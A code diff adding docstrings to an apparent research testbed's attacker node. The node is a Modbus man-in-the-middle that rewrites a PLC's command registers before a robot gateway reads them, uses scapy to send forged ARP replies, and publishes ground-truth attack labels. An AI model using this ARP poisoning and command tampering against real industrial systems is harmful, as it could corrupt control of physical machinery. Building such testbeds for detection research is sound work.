@@ -1,3 +1,12 @@
+"""
+attacker_proxy.py
+What:  The attacker's Modbus man-in-the-middle: reads the PLC's command block, rewrites it with the
+       scenario's attacks, serves the result to the robot gateway and publishes the ground truth;
+       in ARP mode it also poisons the control bridge.
+Core:  ProxyCore.refresh
+Shell: ArpSpoofer, _start_server, AttackerProxy, main
+"""
+
 import threading
 
 from rclpy.node import Node
@@ -18,12 +27,28 @@ UNITS = load("common", "units")
 
 
 class ProxyCore:
+    """Copies the command block from the PLC to the served map through the attacker."""
 
     def __init__(self, attacker):
+        """
+        Purpose:    Sets the attacker.
+        Input:      attacker ModbusAttacker.
+        Output:     None.
+        Complexity: O(1).
+        Hazards:    None.
+        """
         self._attacker = attacker
         self._last_truth = None
 
     def refresh(self, t, upstream, downstream):
+        """
+        Purpose:    One proxy cycle: read upstream, transform, write downstream, copy the safe-stop
+                    coil.
+        Input:      t float s since the first tick; upstream, downstream register stores.
+        Output:     Truth of this cycle.
+        Complexity: O(registers).
+        Hazards:    IOError or OSError when the PLC cannot be read.
+        """
         registers = upstream.read_holding(0, COMMAND_REGISTERS)
         poisoned, truth = self._attacker.transform(t, registers)
         downstream.write_holding(0, poisoned)
@@ -33,8 +58,16 @@ class ProxyCore:
 
 
 class ArpSpoofer:
+    """Sends forged ARP replies so the victim and the gateway talk through the attacker."""
 
     def __init__(self, interface, victim_ip, gateway_ip, period=PARAMS.arp_period_s):
+        """
+        Purpose:    Sets the interface, the two victims and the send period.
+        Input:      interface str; victim_ip, gateway_ip str; period float s.
+        Output:     None.
+        Complexity: O(1).
+        Hazards:    None.
+        """
         self.interface = interface
         self.victim_ip = victim_ip
         self.gateway_ip = gateway_ip
@@ -42,6 +75,13 @@ class ArpSpoofer:
         self._stop = threading.Event()
 
     def _packets(self):
+        """
+        Purpose:    Builds the two forged ARP replies.
+        Input:      None.
+        Output:     (ARP, ARP) scapy packets.
+        Complexity: Two ARP lookups.
+        Hazards:    Needs scapy and NET_RAW.
+        """
         from scapy.all import ARP, getmacbyip
 
         victim_mac = getmacbyip(self.victim_ip)
@@ -52,6 +92,13 @@ class ArpSpoofer:
         )
 
     def run(self):
+        """
+        Purpose:    Sends both replies every period until stopped.
+        Input:      None.
+        Output:     None.
+        Complexity: Runs until stopped.
+        Hazards:    Docker Desktop on WSL2 may drop the packets.
+        """
         from scapy.all import send
 
         to_victim, to_gateway = self._packets()
@@ -61,10 +108,24 @@ class ArpSpoofer:
             self._stop.wait(self.period)
 
     def stop(self):
+        """
+        Purpose:    Asks the send loop to stop.
+        Input:      None.
+        Output:     None.
+        Complexity: O(1).
+        Hazards:    None.
+        """
         self._stop.set()
 
 
 def _start_server(context, host, port):
+    """
+    Purpose:    Serves a register context over Modbus TCP in a daemon thread.
+    Input:      context device context; host str; port int.
+    Output:     threading.Thread.
+    Complexity: Runs until the process ends.
+    Hazards:    Supports both pymodbus argument names.
+    """
     import asyncio
 
     from pymodbus.datastore import ModbusServerContext
@@ -76,6 +137,13 @@ def _start_server(context, host, port):
         server_context = ModbusServerContext(devices=context, single=True)
 
     def run():
+        """
+        Purpose:    Thread body: runs the asyncio Modbus server.
+        Input:      None.
+        Output:     None.
+        Complexity: Runs until the process ends.
+        Hazards:    None.
+        """
         asyncio.run(StartAsyncTcpServer(context=server_context, address=(host, port)))
 
     thread = threading.Thread(target=run, daemon=True)
@@ -84,8 +152,18 @@ def _start_server(context, host, port):
 
 
 class AttackerProxy(Node):
+    """ROS node that runs the proxy and publishes the ground truth."""
 
     def __init__(self):
+        """
+        Purpose:    Loads the scenario, connects to the PLC, starts the served map, optional ARP
+                    spoofing and the tick timer.
+        Input:      None; ROS parameters scenario_file, plc_host, plc_port, listen_host,
+                    listen_port, scan_period (s), mode (redirect or arp), interface, gateway_ip.
+        Output:     None.
+        Complexity: O(attacks).
+        Hazards:    Listening on port 502 needs root or NET_BIND_SERVICE.
+        """
         super().__init__("attacker_proxy")
         self.declare_parameter("scenario_file", "")
         self.declare_parameter("plc_host", "10.203.10.20")
@@ -129,6 +207,13 @@ class AttackerProxy(Node):
         )
 
     def _tick(self):
+        """
+        Purpose:    One proxy cycle and its truth message.
+        Input:      None (timer callback).
+        Output:     None.
+        Complexity: O(registers).
+        Hazards:    Read failures skip the cycle silently.
+        """
         now = self.get_clock().now().nanoseconds * UNITS.ns_to_s
         self._t0 = self._t0 if self._t0 is not None else now
         try:
@@ -138,6 +223,13 @@ class AttackerProxy(Node):
         self._publish_truth(truth)
 
     def _publish_truth(self, truth):
+        """
+        Purpose:    Publishes one AttackTruth message.
+        Input:      truth Truth.
+        Output:     None.
+        Complexity: O(dof).
+        Hazards:    None.
+        """
         msg = AttackTruth()
         msg.header.stamp = self.get_clock().now().to_msg()
         msg.attack_active = bool(truth.attack_active)
@@ -149,12 +241,26 @@ class AttackerProxy(Node):
         self._truth_pub.publish(msg)
 
     def destroy_node(self):
+        """
+        Purpose:    Stops ARP spoofing before the node is destroyed.
+        Input:      None.
+        Output:     None.
+        Complexity: O(1).
+        Hazards:    None.
+        """
         if self._arp is not None:
             self._arp.stop()
         super().destroy_node()
 
 
 def main(args=None):
+    """
+    Purpose:    Entry point: runs the proxy until SIGINT or SIGTERM.
+    Input:      args list or None.
+    Output:     None.
+    Complexity: Runs until stopped.
+    Hazards:    None.
+    """
     init(args=args)
     stop = StopFlag()
     proxy = AttackerProxy()
